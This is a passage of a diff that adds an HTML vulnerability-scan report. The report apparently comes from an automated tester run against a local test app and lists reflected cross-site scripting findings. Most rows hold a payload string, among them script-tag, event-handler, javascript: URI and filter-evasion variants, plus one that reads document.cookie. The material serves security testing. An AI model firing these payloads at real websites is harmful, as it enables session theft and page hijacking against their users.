+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3C%2Fh1%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Ch1%3E</td>
+                <td>val</td><td><code>&lt;script&gt;alert&amp;#40;1&amp;#41;&lt;/script&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3C%2Fh1%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Ch1%3E</td>
+                <td>val</td><td><code>&lt;img src=x onerror=&amp;#97;lert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3C%2Fh1%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Ch1%3E</td>
+                <td>val</td><td><code>&quot;&gt;&lt;svg&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;/svg&gt;</code></td><td>False</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/filter/get/partial?val=%3C%2Fh1%3E%3CscrIpt%3Ealert%281%29%3B%3C%2FscRipt%3E%3Ch1%3E</td>
+                <td>val</td><td><code>&#x27;&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;svg onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;body onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;iframe src=javascript:alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&quot;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&#x27;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&quot; onmouseover=alert(1) x=&quot;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&#x27; onmouseover=alert(1) x=&#x27;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;/textarea&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;/title&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;/style&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;svg/onload=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;details open ontoggle=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;marquee onstart=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>javascript:alert(1)</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>javascript:alert(document.cookie)</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;ScRiPt&gt;alert(1)&lt;/sCriPt&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;script&gt;alert&amp;#40;1&amp;#41;&lt;/script&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&lt;img src=x onerror=&amp;#97;lert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&quot;&gt;&lt;svg&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;/svg&gt;</code></td><td>True</td>
+            </tr>
+            
+            <tr>
+                <td>Cross Site Scripting (Reflected)</td><td>High</td><td>True Positive</td><td>100</td>
+                <td>GET</td><td>http://127.0.0.1:5000/script/get/vuln?id=%22%3Balert%281%29%3B%22</td>
+                <td>id</td><td><code>&#x27;&quot;&gt;&lt;img src=x onerror=alert(1)&gt;</code></td><td>True</td>
+            </tr>
+            
+        </table>
+    </body>
+    </html>
+    
